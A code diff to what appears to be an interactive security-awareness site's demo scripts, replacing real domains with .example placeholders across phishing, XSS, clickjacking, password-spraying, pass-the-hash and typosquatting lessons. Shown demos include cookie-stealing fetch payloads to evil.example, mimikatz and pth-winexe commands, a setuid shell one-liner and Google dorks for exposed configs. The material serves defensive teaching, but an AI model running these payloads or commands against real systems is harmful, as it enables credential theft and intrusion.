@@ -1382,7 +1382,7 @@ const DEMOS = [
           </div>
           <div class="eml-flds">
             <div class="ef"><span class="ef-l">From:</span>
-              <span>PayPal Service &lt;<span class="flag red" data-tip="Real domain is paypal.com. This is paypa1.com (the letter 'l' replaced with '1') — a lookalike domain.">service@paypa1.com</span>&gt;</span>
+              <span>PayPal Service &lt;<span class="flag red" data-tip="Real domain is paypal.com. This is paypa1.example (the letter 'l' replaced with '1') — a lookalike domain.">service@paypa1.example</span>&gt;</span>
             </div>
             <div class="ef"><span class="ef-l">To:</span><span>you@example.com</span></div>
             <div class="ef"><span class="ef-l">Subject:</span>
@@ -1392,13 +1392,13 @@ const DEMOS = [
           <div class="eml-body">
             <p>Dear <span class="flag ylw" data-tip="Legitimate companies know your name. Generic greetings like 'Dear Customer' suggest a mass phishing blast.">'Customer'</span>,</p>
             <p style="margin-top:8px">We noticed unusual login activity. Please verify within 24 hours or your account will be suspended.</p>
-            <p style="margin-top:12px"><span class="flag red" data-tip="This link goes to paypa1-verify.xyz — NOT paypal.com. Always check the actual URL, not the link text."><a class="eml-link bad">Verify My Account →</a></span></p>
+            <p style="margin-top:12px"><span class="flag red" data-tip="This link goes to paypa1-verify.example — NOT paypal.com. Always check the actual URL, not the link text."><a class="eml-link bad">Verify My Account →</a></span></p>
           </div>
         </div>
       </div>`,
     },
     { title:'The Fake Website',
-      desc:'Clicking the link takes you to a convincing clone of PayPal\'s login page. Everything looks legitimate — the logo, the layout, even the URL bar has a lock icon. But the <span class="term" data-tip="A domain is the address of a website — the \'paypal.com\' part of a URL. Attackers register lookalike domains (e.g. paypa1.com) to impersonate real sites.">domain</span> is wrong.',
+      desc:'Clicking the link takes you to a convincing clone of PayPal\'s login page. Everything looks legitimate — the logo, the layout, even the URL bar has a lock icon. But the <span class="term" data-tip="A domain is the address of a website — the \'paypal.com\' part of a URL. Attackers register lookalike domains (e.g. paypa1.example) to impersonate real sites.">domain</span> is wrong.',
       html:`<div class="xss-scene" style="padding:14px">
         <div class="brow">
           <div class="b-bar">
@@ -1407,7 +1407,7 @@ const DEMOS = [
               <div class="b-dot" style="background:#febc2e"></div>
               <div class="b-dot" style="background:#28c840"></div>
             </div>
-            <div class="b-url" style="color:var(--red);font-weight:600">🔒 paypa1-verify.xyz/login</div>
+            <div class="b-url" style="color:var(--red);font-weight:600">🔒 paypa1-verify.example/login</div>
           </div>
           <div class="b-body">
             <div style="text-align:center;padding:8px 0">
@@ -1588,7 +1588,7 @@ const DEMOS = [
       }
     },
     { title:'The Attacker Positions Themselves',
-      desc:'Mallory, the attacker, inserts herself between Alice and Bob. This can happen via <span class="term" data-tip="ARP poisoning sends fake network messages to redirect traffic on a local network, making data flow through the attacker\'s device instead of directly to its destination.">ARP poisoning</span> on a local network, a <span class="term" data-tip="A rogue hotspot is a fake Wi-Fi access point set up by an attacker — like a \'Free Airport WiFi\' network. Anyone who connects has their traffic intercepted.">rogue Wi-Fi hotspot</span>, or <span class="term" data-tip="DNS hijacking corrupts the \'phone book\' of the internet so that a request for \'bank.com\' is secretly redirected to a server controlled by the attacker instead.">DNS hijacking</span>. Neither Alice nor Bob knows Mallory is there.',
+      desc:'Mallory, the attacker, inserts herself between Alice and Bob. This can happen via <span class="term" data-tip="ARP poisoning sends fake network messages to redirect traffic on a local network, making data flow through the attacker\'s device instead of directly to its destination.">ARP poisoning</span> on a local network, a <span class="term" data-tip="A rogue hotspot is a fake Wi-Fi access point set up by an attacker — like a \'Free Airport WiFi\' network. Anyone who connects has their traffic intercepted.">rogue Wi-Fi hotspot</span>, or <span class="term" data-tip="DNS hijacking corrupts the \'phone book\' of the internet so that a request for \'bank.example\' is secretly redirected to a server controlled by the attacker instead.">DNS hijacking</span>. Neither Alice nor Bob knows Mallory is there.',
       html:`<div class="mitm-scene">
         <div class="net-row">
           <div class="net-node"><div class="net-ico act">💻</div><div class="net-lbl">Alice</div></div>
@@ -1761,7 +1761,7 @@ const DEMOS = [
               <div class="cmt-ava" style="background:var(--red-s)">🦹</div>
               <div>
                 <div class="cmt-name" style="color:var(--red)">Attacker</div>
-                <div class="cmt-txt bad">&lt;script&gt;document.cookie='stolen='+document.cookie; fetch('https://evil.com?c='+document.cookie)&lt;/script&gt;</div>
+                <div class="cmt-txt bad">&lt;script&gt;document.cookie='stolen='+document.cookie; fetch('https://evil.example?c='+document.cookie)&lt;/script&gt;</div>
               </div>
             </div>
           </div>
@@ -1776,7 +1776,7 @@ const DEMOS = [
           <div style="background:#1a1828;border-radius:var(--rs);padding:14px;font-family:var(--fm);font-size:12px;line-height:1.8;color:#a9a5d6">
             <span style="color:#cba6f7">INSERT INTO</span> comments (post_id, author, body)<br>
             <span style="color:#cba6f7">VALUES</span> (<span style="color:#a6e3a1">42</span>, <span style="color:#a6e3a1">'Attacker'</span>,<br>
-            <span style="color:#f38ba8">'&lt;script&gt;fetch("evil.com?c="+document.cookie)&lt;/script&gt;'</span>)
+            <span style="color:#f38ba8">'&lt;script&gt;fetch("evil.example?c="+document.cookie)&lt;/script&gt;'</span>)
           </div>
           <div style="display:flex;align-items:center;gap:10px;padding:10px;background:var(--surface);border:1.5px solid var(--bdr);border-radius:var(--rs)">
             <span style="font-size:20px">🗄️</span>
@@ -1937,7 +1937,7 @@ const DEMOS = [
 {
   id:'click', capec:'CAPEC-103', title:'Clickjacking',
   category:'Web', catColor:'#2563eb', difficulty:1,
-  icon:'🖱️', tagline:'2022 PayPal vulnerability: an invisible transfer-confirmation button overlaid on a harmless page tricked logged-in users into sending money to attackers.',
+  icon:'🖱️', tagline:'Hiding a real, invisible payment button under a harmless-looking page so one innocent click sends money. Modeled on a clickjacking issue a researcher reported to PayPal in 2022.',
   steps:[
     { title:'A Harmless-Looking Game Page',
       desc:'The victim visits what looks like a fun sweepstakes page. There\'s a big "Spin Now" button. Nothing seems wrong — but an invisible <span class="term" data-tip="An iframe (inline frame) embeds one webpage inside another. Attackers use them at near-zero opacity — fully invisible, but still clickable — to overlay a hidden action on top of a visible one.">iframe</span> is already loaded underneath it, pre-filled with a PayPal transfer to the attacker\'s account.',
@@ -1989,9 +1989,9 @@ const DEMOS = [
             <div class="pp-frame">
               <div class="pp-logo-txt">Pay<span style="color:#009cde">Pal</span></div>
               <div class="pp-lbl">From</div>
-              <div class="pp-val">victim@email.com &nbsp;✓ logged in</div>
+              <div class="pp-val">victim@email.example &nbsp;✓ logged in</div>
               <div class="pp-lbl">To</div>
-              <div class="pp-val">paypal@hacker.me</div>
+              <div class="pp-val">paypal@hacker.example</div>
               <div class="pp-lbl">Amount</div>
               <div class="pp-amt-big">$500.00</div>
               <button class="pp-cta">Confirm &amp; Send</button>
@@ -2014,18 +2014,18 @@ const DEMOS = [
           <div style="flex:1;min-width:120px;background:var(--red-s);border:1.5px solid var(--red);border-radius:var(--rs);padding:14px;text-align:center">
             <div style="font-size:24px;margin-bottom:8px">💸</div>
             <div style="font-size:12px;font-weight:700;color:var(--red);margin-bottom:4px">Reality:</div>
-            <div style="font-size:11px;color:var(--fg2);line-height:1.6">PayPal sent<br>$500 to<br>paypal@hacker.me</div>
+            <div style="font-size:11px;color:var(--fg2);line-height:1.6">PayPal sent<br>$500 to<br>paypal@hacker.example</div>
           </div>
         </div>
         <div class="pp-frame">
           <div class="pp-logo-txt">Pay<span style="color:#009cde">Pal</span></div>
           <div style="font-size:13px;font-weight:700;color:#008000;margin-bottom:4px">✓ Payment Sent</div>
-          <div style="font-size:11px;color:#555;line-height:1.6">$500.00 sent to paypal@hacker.me<br><span style="color:#999">Transaction ID: 7F3K-HACKED-9Q2</span></div>
+          <div style="font-size:11px;color:#555;line-height:1.6">$500.00 sent to paypal@hacker.example<br><span style="color:#999">Transaction ID: 7F3K-HACKED-9Q2</span></div>
         </div>
       </div>`
     },
-    { title:'How PayPal Fixed It',
-      desc:'Security researchers disclosed this in 2022 via <a class="ref-link" href="https://hackerone.com/paypal" target="_blank" rel="noopener">HackerOne</a>. PayPal\'s fix combined frame-blocking headers with mandatory re-authentication for any money transfer — so even a clickjacked click can\'t complete without a password prompt. (<a class="ref-link" href="https://owasp.org/www-community/attacks/Clickjacking" target="_blank" rel="noopener">OWASP Clickjacking guide</a>)',
+    { title:'Defense: Refuse to Be Framed',
+      desc:'This scenario is illustrative. A researcher reported a similar clickjacking issue to PayPal in 2022 through its <a class="ref-link" href="https://hackerone.com/paypal" target="_blank" rel="noopener">HackerOne</a> bug bounty program. The standard defenses: send frame-blocking headers so other sites can\'t embed sensitive pages, and require re-authentication for money transfers — so even a clickjacked click can\'t complete without a password prompt. (<a class="ref-link" href="https://owasp.org/www-community/attacks/Clickjacking" target="_blank" rel="noopener">OWASP Clickjacking guide</a>)',
       html:`<div class="vpad">
         <div style="display:flex;flex-direction:column;gap:10px">
           <div style="background:#1a1828;border-radius:var(--rs);padding:14px;font-family:var(--fm);font-size:12px;line-height:1.9;color:#a9a5d6">
@@ -2063,7 +2063,7 @@ const DEMOS = [
           <div class="osint-item"><div class="oi-lbl">Employer</div><div class="oi-val">Acme Corp — IT Dept</div></div>
           <div class="osint-item"><div class="oi-lbl">Manager</div><div class="oi-val">Lisa Chen (LinkedIn)</div></div>
           <div class="osint-item"><div class="oi-lbl">Office Location</div><div class="oi-val">Denver, CO</div></div>
-          <div class="osint-item"><div class="oi-lbl">Email Format</div><div class="oi-val">jsmith@acme.com</div></div>
+          <div class="osint-item"><div class="oi-lbl">Email Format</div><div class="oi-val">jsmith@acme.example</div></div>
           <div class="osint-item"><div class="oi-lbl">Tech Stack</div><div class="oi-val">Okta SSO, Azure (job posts)</div></div>
         </div>
         <div class="callout org" style="margin-top:10px">None of this required any hacking. It's all publicly visible — and it's enough to impersonate a trusted insider.</div>
@@ -2152,7 +2152,7 @@ const DEMOS = [
       init(){}
     },
     { title:'Defense: CSRF Tokens',
-      desc:'Modern frameworks embed a unique, random <span class="term" data-tip="A secret value the server places in every form. Forged cross-site requests can\'t include the right token because the attacker\'s page can\'t read your other site\'s HTML.">CSRF token</span> in every form. Because the attacker\'s page can\'t read the token (blocked by the browser\'s <span class="term" data-tip="A browser rule preventing a page on evil.com from reading data from bank.com. It stops cross-site JavaScript reads, but NOT cross-site form submissions — hence the need for CSRF tokens.">Same-Origin Policy</span>), forged requests are rejected. Also set <span class="term" data-tip="A cookie attribute that tells the browser to only send the cookie when navigating from the same site. SameSite=Strict prevents the cookie from being sent in cross-site form submissions at all.">SameSite=Strict</span> on session cookies.',
+      desc:'Modern frameworks embed a unique, random <span class="term" data-tip="A secret value the server places in every form. Forged cross-site requests can\'t include the right token because the attacker\'s page can\'t read your other site\'s HTML.">CSRF token</span> in every form. Because the attacker\'s page can\'t read the token (blocked by the browser\'s <span class="term" data-tip="A browser rule preventing a page on evil.example from reading data from bank.example. It stops cross-site JavaScript reads, but NOT cross-site form submissions — hence the need for CSRF tokens.">Same-Origin Policy</span>), forged requests are rejected. Also set <span class="term" data-tip="A cookie attribute that tells the browser to only send the cookie when navigating from the same site. SameSite=Strict prevents the cookie from being sent in cross-site form submissions at all.">SameSite=Strict</span> on session cookies.',
       html:`<div class="vpad" style="display:flex;flex-direction:column;gap:8px">
         <div class="qbox" style="line-height:1.8;font-size:11px">
 <span class="qcmt">&lt;!-- Legitimate form from bank.example.com --&gt;</span>
@@ -2179,7 +2179,7 @@ const DEMOS = [
         <div class="breach-row">
           <div class="breach-box" style="background:var(--red-s);border-color:var(--red)">
             <div style="font-weight:700;color:var(--red);margin-bottom:6px">📤 Leaked Database</div>
-            <div style="font-family:var(--fm);font-size:11px;line-height:1.9;color:var(--fg2)">alice@mail.com : pass1234<br>bob@mail.com : qwerty99<br>carol@mail.com : sunshine1<br><span style="color:var(--fgm)">…4.2 million more…</span></div>
+            <div style="font-family:var(--fm);font-size:11px;line-height:1.9;color:var(--fg2)">alice@mail.example : pass1234<br>bob@mail.example : qwerty99<br>carol@mail.example : sunshine1<br><span style="color:var(--fgm)">…4.2 million more…</span></div>
           </div>
           <div style="font-size:22px;align-self:center;padding:0 4px">→</div>
           <div class="breach-box" style="background:var(--orange-s);border-color:var(--orange)">
@@ -2207,10 +2207,10 @@ const DEMOS = [
       init(viz){
         const log=viz.querySelector('#stuff-log');
         const phases=[
-          {id:'sp0',res:'FAIL',cls:'fail',msg:'🏦 Bank: alice@mail.com — FAIL'},
-          {id:'sp1',res:'WIN',cls:'win',msg:'📧 Email: alice@mail.com — ✓ SUCCESS! Inbox compromised'},
-          {id:'sp2',res:'FAIL',cls:'fail',msg:'🛒 Shop: alice@mail.com — FAIL'},
-          {id:'sp3',res:'WIN',cls:'win',msg:'☁️ Cloud: carol@mail.com — ✓ SUCCESS! Files exposed'},
+          {id:'sp0',res:'FAIL',cls:'fail',msg:'🏦 Bank: alice@mail.example — FAIL'},
+          {id:'sp1',res:'WIN',cls:'win',msg:'📧 Email: alice@mail.example — ✓ SUCCESS! Inbox compromised'},
+          {id:'sp2',res:'FAIL',cls:'fail',msg:'🛒 Shop: alice@mail.example — FAIL'},
+          {id:'sp3',res:'WIN',cls:'win',msg:'☁️ Cloud: carol@mail.example — ✓ SUCCESS! Files exposed'},
         ];
         let i=0;
         function next(){
@@ -2323,7 +2323,7 @@ const DEMOS = [
         <div class="qbox" style="line-height:1.8;font-size:11px">
 <span class="qcmt"># Captured HTTP login — everything visible:</span>
 <span class="qkw">POST</span> /login HTTP/1.1
-Host: insecure-forum.com
+Host: insecure-forum.example
 <span class="qinj">username=alice&password=hunter2</span>
 
 <span class="qcmt"># Session cookie captured from subsequent request:</span>
@@ -2533,7 +2533,7 @@ Host: insecure-forum.com
         </div>
         <div class="osint-row">
           <div class="osint-src"><div class="os-lbl">Twitter</div>"So excited to be presenting at DevConf next Tuesday with the Phoenix team!"</div>
-          <div class="osint-src"><div class="os-lbl">Breachdb</div>alice.chen@acmecorp.com — email confirmed from prior leak</div>
+          <div class="osint-src"><div class="os-lbl">Breachdb</div>alice.chen@acmecorp.example — email confirmed from prior leak</div>
         </div>
       </div>`,
       init(){}
@@ -2544,11 +2544,11 @@ Host: insecure-forum.com
         <div class="eml-card">
           <div class="eml-bar"><div class="eml-dots"><div class="eml-dot" style="background:#ff5f56"></div><div class="eml-dot" style="background:#febc2e"></div><div class="eml-dot" style="background:#28c840"></div></div><span>Mail</span></div>
           <div class="eml-flds">
-            <div class="ef"><span class="ef-l">From:</span><span class="flag red" data-tip="Domain is b0b-martinez.com — not acmecorp.com">bob-martinez@b0b-martinez.com</span></div>
-            <div class="ef"><span class="ef-l">To:</span> alice.chen@acmecorp.com</div>
+            <div class="ef"><span class="ef-l">From:</span><span class="flag red" data-tip="Domain is b0b-martinez.example — not acmecorp.example">bob-martinez@b0b-martinez.example</span></div>
+            <div class="ef"><span class="ef-l">To:</span> alice.chen@acmecorp.example</div>
             <div class="ef"><span class="ef-l">Subject:</span> <strong>Project Phoenix — urgent code review needed</strong></div>
           </div>
-          <div class="eml-body" style="font-size:12px">Hi Alice,<br><br>I need you to review the updated auth module before your DevConf presentation Tuesday. I\'ve shared the file here — please check the credentials section urgently.<br><br><span class="eml-link bad">https://acmecorp-phoenix.com/auth-review.docx</span><br><br>— Bob</div>
+          <div class="eml-body" style="font-size:12px">Hi Alice,<br><br>I need you to review the updated auth module before your DevConf presentation Tuesday. I\'ve shared the file here — please check the credentials section urgently.<br><br><span class="eml-link bad">https://acmecorp-phoenix.example/auth-review.docx</span><br><br>— Bob</div>
         </div>
       </div>`,
       init(){}
@@ -2556,7 +2556,7 @@ Host: insecure-forum.com
     { title:'Defense: Verify Out-of-Band',
       desc:'When a message creates urgency and asks you to click a link or share credentials — especially from a "known" person — verify it through a completely different channel. Call Bob on his known extension. Don\'t reply to the email or click any link first. Check the actual sender domain carefully.',
       html:`<div class="vpad">
-        <div class="callout grn">✅ Verify unexpected requests <strong>out-of-band</strong> — phone, Slack, in person — never via the channel the attacker initiated<br><br>✅ Hover over links before clicking. <code>b0b-martinez.com</code> ≠ <code>acmecorp.com</code><br><br>✅ Organization-wide security training with simulated spear phishing significantly reduces click rates</div>
+        <div class="callout grn">✅ Verify unexpected requests <strong>out-of-band</strong> — phone, Slack, in person — never via the channel the attacker initiated<br><br>✅ Hover over links before clicking. <code>b0b-martinez.example</code> ≠ <code>acmecorp.example</code><br><br>✅ Organization-wide security training with simulated spear phishing significantly reduces click rates</div>
       </div>`,
       init(){}
     },
@@ -2589,7 +2589,7 @@ Host: insecure-forum.com
       html:`<div class="vpad" style="display:flex;flex-direction:column;gap:8px">
         <div class="qbox" style="font-size:11px;line-height:1.8">
 <span class="qcmt">// XSS payload steals cookie:</span>
-<span class="qinj">fetch('https://evil.com/steal?c=' + document.cookie)</span>
+<span class="qinj">fetch('https://evil.example/steal?c=' + document.cookie)</span>
 
 <span class="qcmt">// Attacker receives:</span>
 <span class="qhi">session=eyJhbGciOi...long...random</span>
@@ -2697,11 +2697,11 @@ Host: insecure-forum.com
         <div style="display:flex;gap:10px">
           <div style="flex:1;border:1.5px solid var(--red);border-radius:var(--rs);padding:10px;background:var(--red-s)">
             <div style="font-weight:700;font-size:11px;color:var(--red);margin-bottom:6px">❌ Brute Force — triggers lockout</div>
-            <div style="font-family:var(--fm);font-size:10px;line-height:1.9;color:var(--fg2)">alice@corp.com: pass1 ✗<br>alice@corp.com: pass2 ✗<br>alice@corp.com: pass3 ✗<br><span style="color:var(--red)">alice@corp.com: LOCKED 🔒</span></div>
+            <div style="font-family:var(--fm);font-size:10px;line-height:1.9;color:var(--fg2)">alice@corp.example: pass1 ✗<br>alice@corp.example: pass2 ✗<br>alice@corp.example: pass3 ✗<br><span style="color:var(--red)">alice@corp.example: LOCKED 🔒</span></div>
           </div>
           <div style="flex:1;border:1.5px solid var(--orange);border-radius:var(--rs);padding:10px;background:var(--orange-s)">
             <div style="font-weight:700;font-size:11px;color:var(--orange);margin-bottom:6px">⚠️ Spraying — stays under radar</div>
-            <div style="font-family:var(--fm);font-size:10px;line-height:1.9;color:var(--fg2)">alice@corp.com: Spring2024! ✗<br>bob@corp.com: Spring2024! ✗<br>carol@corp.com: Spring2024! ✓<br><span style="color:var(--green)">carol — account accessed!</span></div>
+            <div style="font-family:var(--fm);font-size:10px;line-height:1.9;color:var(--fg2)">alice@corp.example: Spring2024! ✗<br>bob@corp.example: Spring2024! ✗<br>carol@corp.example: Spring2024! ✓<br><span style="color:var(--green)">carol — account accessed!</span></div>
           </div>
         </div>
         <div class="info-box">Spraying is especially effective against corporate accounts — companies often force password resets quarterly, and users predictably choose <code>Season+Year+!</code></div>
@@ -2709,14 +2709,14 @@ Host: insecure-forum.com
       init(){}
     },
     { title:'Finding Usernames is Easy',
-      desc:'Corporate email formats are predictable (<code class="ic">firstname.lastname@company.com</code>). LinkedIn, company websites, and email headers reveal real addresses. The attacker builds a list of valid usernames before the spray begins.',
+      desc:'Corporate email formats are predictable (<code class="ic">firstname.lastname@company.example</code>). LinkedIn, company websites, and email headers reveal real addresses. The attacker builds a list of valid usernames before the spray begins.',
       html:`<div class="vpad" style="display:flex;flex-direction:column;gap:8px">
         <div class="qbox" style="font-size:11px;line-height:1.8">
 <span class="qcmt"># Target list assembled from LinkedIn:</span>
-alice.chen@acmecorp.com
-bob.martinez@acmecorp.com
-carol.white@acmecorp.com
-dave.kim@acmecorp.com
+alice.chen@acmecorp.example
+bob.martinez@acmecorp.example
+carol.white@acmecorp.example
+dave.kim@acmecorp.example
 <span class="qcmt">…240 more addresses…</span>
 
 <span class="qcmt"># Try one password — wait 30 min — try the next:</span>
@@ -2747,7 +2747,7 @@ dave.kim@acmecorp.com
       html:`<div class="vpad" style="display:flex;flex-direction:column;gap:10px">
         <div class="qbox" style="font-size:11px;line-height:1.8">
 <span class="qcmt"># config.js — accidentally committed to GitHub</span>
-<span class="qkw">const</span> DB_HOST = <span class="qstr">'db.internal.acme.com'</span>
+<span class="qkw">const</span> DB_HOST = <span class="qstr">'db.internal.acme.example'</span>
 <span class="qkw">const</span> DB_PASS = <span class="qinj">'SuperSecret123!'</span>  <span class="qcmt">← hardcoded!</span>
 <span class="qkw">const</span> AWS_KEY = <span class="qinj">'AKIAIOSFODNN7EXAMPLE'</span>  <span class="qcmt">← AWS key!</span>
 <span class="qkw">const</span> STRIPE_SECRET = <span class="qinj">'sk_live_XXXXXXXX...'</span>
@@ -2957,7 +2957,7 @@ dave.kim@acmecorp.com
   <span class="qcmt">…hundreds more…</span>
 }
         </div>
-        <div class="info-box">In 2021, the <strong>colors</strong> npm package (19M weekly downloads) was sabotaged by its own author — all apps that upgraded automatically got broken.</div>
+        <div class="info-box">In January 2022, the maintainer of the <strong>colors</strong> npm package (about 20M weekly downloads) deliberately sabotaged it: new releases sent apps into an infinite loop of garbage output, breaking every project that upgraded automatically.</div>
       </div>`,
       init(){}
     },
@@ -2975,10 +2975,10 @@ dave.kim@acmecorp.com
         const log=viz.querySelector('#sc-log');
         if(!log) return;
         const msgs=[
-          '☑️ colors v1.4.0 — legitimate, used by 19M weekly',
+          '☑️ chroma-fx v2.3.0 (fictional) — legitimate, widely used',
           '🦹 Attacker compromises maintainer account',
-          '🦹 Malicious v1.4.1 published: adds backdoor to postinstall',
-          '📦 19 million apps auto-upgrade and run attacker\'s code',
+          '🦹 Malicious v2.3.1 published: adds backdoor to postinstall',
+          '📦 Thousands of apps auto-upgrade and run attacker\'s code',
         ];
         let i=0;
         function tick(){
@@ -3115,7 +3115,7 @@ $ python3 -c <span class="qstr">"import os; os.setuid(0); os.system('/bin/sh')"<
       desc:'<span class="term" data-tip="Open Source Intelligence — gathering information from publicly available sources: websites, social media, domain records, search engines, job postings, and more.">OSINT</span> (Open Source Intelligence) requires no hacking. Job postings reveal tech stacks. LinkedIn reveals org charts. WHOIS reveals IP ranges. Shodan reveals exposed services. Attackers build a complete picture before writing a single line of exploit code.',
       html:`<div class="vpad">
         <div class="osint-row">
-          <div class="osint-src"><div class="os-lbl">Shodan</div>acmecorp.com open ports:<br>22/SSH, 443/HTTPS, 3389/RDP</div>
+          <div class="osint-src"><div class="os-lbl">Shodan</div>acmecorp.example open ports:<br>22/SSH, 443/HTTPS, 3389/RDP</div>
           <div class="osint-src"><div class="os-lbl">LinkedIn</div>AcmeCorp uses AWS, runs Node.js — 3 DevOps roles open</div>
         </div>
         <div class="osint-row">
@@ -3131,14 +3131,14 @@ $ python3 -c <span class="qstr">"import os; os.setuid(0); os.system('/bin/sh')"<
       html:`<div class="vpad" style="display:flex;flex-direction:column;gap:8px">
         <div class="qbox" style="font-size:11px;line-height:1.8">
 <span class="qcmt"># Find exposed config files:</span>
-site:acmecorp.com filetype:env
-site:acmecorp.com filetype:xml inurl:config
+site:acmecorp.example filetype:env
+site:acmecorp.example filetype:xml inurl:config
 
 <span class="qcmt"># Find login pages:</span>
-site:acmecorp.com inurl:admin OR inurl:login
+site:acmecorp.example inurl:admin OR inurl:login
 
 <span class="qcmt"># Find accidentally exposed directories:</span>
-site:acmecorp.com intitle:"Index of /"
+site:acmecorp.example intitle:"Index of /"
         </div>
         <div class="callout org">These queries take seconds. GHDB (Google Hacking Database) maintains thousands of pre-built dorks for common misconfigurations.</div>
       </div>`,
@@ -3167,7 +3167,7 @@ site:acmecorp.com intitle:"Index of /"
 <span class="qcmt"># Normal login stores hash in memory (LSASS process):</span>
 Username: alice
 Password: <span class="qstr">hunter2</span>
-NTLM hash: <span class="qhi">aad3b435b51404eeaad3b435b51404ee</span>
+NTLM hash: <span class="qhi">6608e4bc7b2b7a5f77ce3573570775af</span>
 
 <span class="qcmt"># Authentication challenge-response uses the HASH, not the password:</span>
 Server: <span class="qkw">challenge</span> = random_nonce
@@ -3184,10 +3184,10 @@ Client: <span class="qkw">response</span> = HMAC(<span class="qhi">NTLMhash</spa
 <span class="qcmt"># Dump credentials from memory (requires admin):</span>
 mimikatz$ sekurlsa::logonpasswords
 <span class="qinj">Username: alice
-NTLM: aad3b435b51404eeaad3b435b51404ee</span>
+NTLM: 6608e4bc7b2b7a5f77ce3573570775af</span>
 
 <span class="qcmt"># Authenticate to another machine using ONLY the hash:</span>
-$ pth-winexe -U 'DOMAIN/alice%aad3b435...' //192.168.1.50 cmd.exe
+$ pth-winexe -U 'DOMAIN/alice%6608e4bc...' //192.168.1.50 cmd.exe
 <span class="qhi">Microsoft Windows [Version 10.0.19044]
 C:\Windows\system32&gt;</span>
         </div>
@@ -4976,7 +4976,7 @@ calc(<span class="t-err">"process.env.DB_PASSWORD"</span>)  &#8594; <span class=
   icon:'🔤', tagline:'Registering a misspelled version of a real domain to catch people who fat-finger the address.',
   steps:[
     { title:'One Slip of the Finger',
-      desc:'You bank at Northwind and go to type <code class="ic">northwind.com</code> into the address bar. In a hurry, your finger misses the second <strong>o</strong>. Attackers have already <em>registered</em> that exact misspelling and are waiting for visitors.',
+      desc:'You bank at Northwind and go to type <code class="ic">northwind.example</code> into the address bar. In a hurry, your finger misses the second <strong>o</strong>. Attackers have already <em>registered</em> that exact misspelling and are waiting for visitors.',
       html:`<div class="typosquat-scene">
         <div class="brow">
           <div class="b-bar">
@@ -4990,7 +4990,7 @@ calc(<span class="t-err">"process.env.DB_PASSWORD"</span>)  &#8594; <span class=
       init(viz){
         const url=viz.querySelector('#typosquat-url');
         if(!url) return;
-        const target='nrthwind.com';
+        const target='nrthwind.example';
         let i=8;
         function type(){
           if(i>target.length){ return; }
@@ -5002,12 +5002,12 @@ calc(<span class="t-err">"process.env.DB_PASSWORD"</span>)  &#8594; <span class=
       }
     },
     { title:'A Different Site, Same Look',
-      desc:'<code class="ic">nrthwind.com</code> (missing an <strong>o</strong>) is a completely separate website owned by the attacker — but it is a pixel-perfect copy of the real bank\'s login page. Nothing looks off, and it even has a padlock, because <span class="term" data-tip="HTTPS lock icon: it only means traffic to the site is encrypted. Anyone can get a free certificate for any domain they own — including a typosquatted one — so the lock does not prove the site is who you think.">anyone can get a free HTTPS certificate</span> for a domain they own.',
+      desc:'<code class="ic">nrthwind.example</code> (missing an <strong>o</strong>) is a completely separate website owned by the attacker — but it is a pixel-perfect copy of the real bank\'s login page. Nothing looks off, and it even has a padlock, because <span class="term" data-tip="HTTPS lock icon: it only means traffic to the site is encrypted. Anyone can get a free certificate for any domain they own — including a typosquatted one — so the lock does not prove the site is who you think.">anyone can get a free HTTPS certificate</span> for a domain they own.',
       html:`<div class="typosquat-scene">
         <div class="brow">
           <div class="b-bar">
             <div class="b-dots"><div class="b-dot" style="background:#ff5f57"></div><div class="b-dot" style="background:#febc2e"></div><div class="b-dot" style="background:#28c840"></div></div>
-            <div class="b-url" style="color:var(--red);font-weight:600">🔒 n<span class="typosquat-miss">●</span>rthwind.com/login</div>
+            <div class="b-url" style="color:var(--red);font-weight:600">🔒 n<span class="typosquat-miss">●</span>rthwind.example/login</div>
           </div>
           <div class="b-body" style="text-align:center">
             <div style="font-size:18px;font-weight:800;color:#1a4fd6;margin:4px 0 2px">🏦 Northwind Bank</div>
@@ -5017,17 +5017,17 @@ calc(<span class="t-err">"process.env.DB_PASSWORD"</span>)  &#8594; <span class=
           </div>
         </div>
         <div class="typosquat-cmp">
-          <div class="typosquat-cmp-row"><span class="typosquat-ok">✓ real</span><span class="typosquat-mono">n<b>o</b>rthwind.com</span></div>
-          <div class="typosquat-cmp-row"><span class="typosquat-bad">✗ fake</span><span class="typosquat-mono">n<span class="typosquat-gap">_</span>rthwind.com</span></div>
+          <div class="typosquat-cmp-row"><span class="typosquat-ok">✓ real</span><span class="typosquat-mono">n<b>o</b>rthwind.example</span></div>
+          <div class="typosquat-cmp-row"><span class="typosquat-bad">✗ fake</span><span class="typosquat-mono">n<span class="typosquat-gap">_</span>rthwind.example</span></div>
         </div>
       </div>`
     },
     { title:'Credentials Captured',
       desc:'You type your username and password out of habit. They go straight to the attacker\'s server. To hide the theft, the fake page forwards you to the <em>real</em> Northwind site, which simply shows its normal login screen — so you assume you mistyped your password and try again.',
       html:`<div class="typosquat-scene">
-        <div class="termbox" id="typosquat-term"><span class="t-prompt">attacker@nrthwind.com:~$</span> <span class="t-cmd">tail -f captured.log</span>
+        <div class="termbox" id="typosquat-term"><span class="t-prompt">attacker@nrthwind.example:~$</span> <span class="t-cmd">tail -f captured.log</span>
 <span class="t-out" id="typosquat-out"></span></div>
-        <div class="callout red" id="typosquat-call" style="display:none">Defense preview: a <strong>password manager</strong> was never going to autofill here — it only fills on <code class="ic">northwind.com</code>, the exact domain it saved. On the misspelled site, nothing pops up.</div>
+        <div class="callout red" id="typosquat-call" style="display:none">Defense preview: a <strong>password manager</strong> was never going to autofill here — it only fills on <code class="ic">northwind.example</code>, the exact domain it saved. On the misspelled site, nothing pops up.</div>
       </div>`,
       init(viz){
         const out=viz.querySelector('#typosquat-out');
@@ -5036,7 +5036,7 @@ calc(<span class="t-err">"process.env.DB_PASSWORD"</span>)  &#8594; <span class=
           '[09:14:02] visitor from typo redirect',
           '[09:14:19] user = dana.okafor',
           '[09:14:19] pass = Nw!summer24',
-          '[09:14:20] forwarding victim → real northwind.com'
+          '[09:14:20] forwarding victim → real northwind.example'
         ];
         let i=0;
         function add(){
@@ -5052,7 +5052,7 @@ calc(<span class="t-err">"process.env.DB_PASSWORD"</span>)  &#8594; <span class=
       html:`<div class="typosquat-scene">
         <div class="typosquat-fix">
           <div class="typosquat-fix-i"><span>🔖</span><div><strong>Bookmark the real site.</strong> Open your bank from a saved bookmark instead of typing it each time.</div></div>
-          <div class="typosquat-fix-i"><span>🔑</span><div><strong>Let a password manager fill it.</strong> It refuses to autofill on <code class="ic">nrthwind.com</code> — a silent warning you\'re on the wrong site.</div></div>
